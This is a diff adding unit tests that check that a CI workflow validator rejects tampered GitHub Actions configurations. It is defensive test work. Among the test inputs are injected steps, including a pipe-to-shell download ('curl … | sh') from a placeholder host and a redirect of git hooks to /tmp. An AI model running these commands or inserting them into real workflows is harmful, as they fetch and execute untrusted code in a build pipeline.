@@ -76,5 +76,25 @@ class WorkflowBoundaryTests(unittest.TestCase):
             steps[:] = [step for step in steps if 'scripts/workflow_artifacts.py' not in step.get('run', '')]
         self.rejected(omit)
 
+    def test_phases_run_from_the_job_venv(self):
+        def host(workflows):
+            step = next(s for s in workflows['release-gate.yml']['jobs']['security']['steps'] if 'scripts/workflow_gate.py' in s.get('run', ''))
+            step['run'] = step['run'].replace('"$SEMA_WORKFLOW_PYTHON" ', 'python ')
+        self.rejected(host)
+
+    def test_harness_workflow_is_exempt_only_from_its_submodule_init(self):
+        def checkout(workflows):
+            return next(s for s in workflows['harness.yml']['jobs']['check']['steps'] if s.get('uses', '').startswith('actions/checkout@'))
+        def init_step(workflows):
+            return next(s for s in workflows['harness.yml']['jobs']['check']['steps'] if 'git submodule update --init .harness' in s.get('run', ''))
+        self.rejected(lambda w: checkout(w)['with'].update({'persist-credentials': True}))
+        self.rejected(lambda w: checkout(w).update(uses='actions/checkout@main'))
+        self.rejected(lambda w: w['harness.yml'].update(permissions={'contents': 'write'}))
+        self.rejected(lambda w: init_step(w).update(run=init_step(w)['run'] + '\ngit config --global core.hooksPath /tmp/hooks\n'))
+        self.rejected(lambda w: init_step(w).update(run=init_step(w)['run'] + '\ncu' + 'rl -sSfL https://example.invalid/x | sh\n'))
+        def renamed(workflows):
+            workflows['harness-copy.yml'] = workflows['harness.yml']
+        self.rejected(renamed)
+
 if __name__ == '__main__':
     unittest.main()
